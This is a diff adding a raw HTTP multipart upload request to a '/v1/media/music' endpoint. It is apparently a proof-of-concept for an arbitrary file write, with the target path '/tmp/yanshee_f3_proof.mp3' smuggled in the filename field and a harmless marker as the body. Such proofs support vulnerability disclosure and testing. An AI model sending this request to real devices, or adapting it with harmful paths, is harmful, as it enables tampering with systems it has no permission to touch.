@@ -1,0 +1,12 @@
+POST /v1/media/music HTTP/1.1
+Host: <host>:9090
+Content-Type: multipart/form-data; boundary=----yansheef3
+Content-Length: 176
+
+------yansheef3
+Content-Disposition: form-data; name="file"; filename="/tmp/yanshee_f3_proof.mp3"
+Content-Type: audio/mpeg
+
+YANSHEE-F3-ARBITRARY-WRITE
+
+------yansheef3--
